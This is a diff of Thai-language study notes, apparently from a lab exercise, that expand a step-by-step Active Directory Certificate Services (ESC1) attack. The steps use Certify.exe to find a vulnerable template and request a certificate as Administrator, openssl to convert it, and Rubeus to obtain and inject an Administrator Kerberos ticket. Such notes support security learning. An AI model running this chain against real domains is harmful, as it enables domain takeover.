@@ -19,20 +19,36 @@
 
 **วิธีที่: [[Certify.exe]]**
 
-1.หา Template ที่มีช่องโหว่
+**ขั้นที่ 1 — หา Template ที่มีช่องโหว่**
+
 ```powershell
 Certify.exe find /enrolleeSuppliesSubject
 ```
 
-2.ขอ Certificate ในชื่อ Administrator
+**ขั้นที่ 2 — ขอ Certificate ในชื่อ Administrator**
+
 ```powershell
 Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:"HTTPSCertificates" /altname:administrator
 ```
 
-วิธีที่ 3: เอา Certificate ไปแลก Kerberos Ticket
+→ ได้ **cert.pem** มาครับ
+
+**ขั้นที่ 3 — แปลง .pem เป็น .pfx**
+
 ```powershell
-Rubeus.exe asktgt /user:administrator /certificate:esc1.pfx /password:SecretPass@123 
+openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out esc1.pfx
 ```
+
+→ ระหว่างรันจะถามตั้ง Password → ใส่ **SecretPass@123**  
+→ ได้ **esc1.pfx** มาครับ
+
+**ขั้นที่ 4 — เอา Certificate ไปแลก Kerberos Ticket**
+
+```powershell
+Rubeus.exe asktgt /user:administrator /certificate:esc1.pfx /password:SecretPass@123 /ptt
+```
+
+→ ได้ TGT ของ Administrator เลยครับ
 
 ---
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
